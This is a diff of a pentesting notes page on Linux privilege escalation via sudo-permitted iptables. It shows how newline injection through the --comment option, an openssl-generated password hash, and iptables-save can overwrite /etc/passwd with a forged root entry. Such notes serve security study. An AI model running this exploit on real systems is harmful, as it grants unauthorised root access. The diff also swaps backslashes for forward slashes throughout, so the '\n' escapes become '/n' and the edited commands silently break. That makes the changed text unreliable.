@@ -1,4 +1,4 @@
----
+﻿---
 description: >-
   Sudo (iptables) notes for Linux privilege escalation, with enumeration steps, exploitation examples, and reporting-focused validation.
 icon: terminal
@@ -30,11 +30,11 @@ Take a simple example of a `iptables` command to add a firewall rule:
 sudo iptables -A INPUT -i lo -j ACCEPT
 ```
 
-> Comments (up to 256 characters) can be added to any rule using the `--comment` option. \
+> Comments (up to 256 characters) can be added to any rule using the `--comment` option. /
 > Here is an example:
 
 ```bash
-sudo iptables -A INPUT -i lo -j ACCEPT -m comment --comment $'\nwhoami\n'
+sudo iptables -A INPUT -i lo -j ACCEPT -m comment --comment $'/nwhoami/n'
 ```
 
 This works, and can be checked with the following command:
@@ -53,7 +53,7 @@ sudo /usr/sbin/iptables-save -f test
 
 The steps to exploit this vulnerability and gain privilege escalation are:
 
-1. **Generate encrypted root password**\
+1. **Generate encrypted root password**/
    Use `openssl` to encrypt the new password in the appropriate format:
 
 ```bash
@@ -62,12 +62,12 @@ openssl passwd jordan1234
 
 $1$l.gPAsBk$R9avz6cb3xAGhuCvecolm0
 
-2. **Inject Password Change command**\
+2. **Inject Password Change command**/
    Using the `--comment` option, inject the following command to change the root password
 
 {% code overflow="wrap" %}
 ```bash
-sudo /usr/sbin/iptables -A INPUT -i lo -j ACCEPT -m comment --comment $'\nroot:$1$l.gPAsBk$R9avz6cb3xAGhuCvecolm0:root:/root:/bin/bash\n'
+sudo /usr/sbin/iptables -A INPUT -i lo -j ACCEPT -m comment --comment $'/nroot:$1$l.gPAsBk$R9avz6cb3xAGhuCvecolm0:root:/root:/bin/bash/n'
 ```
 {% endcode %}
 
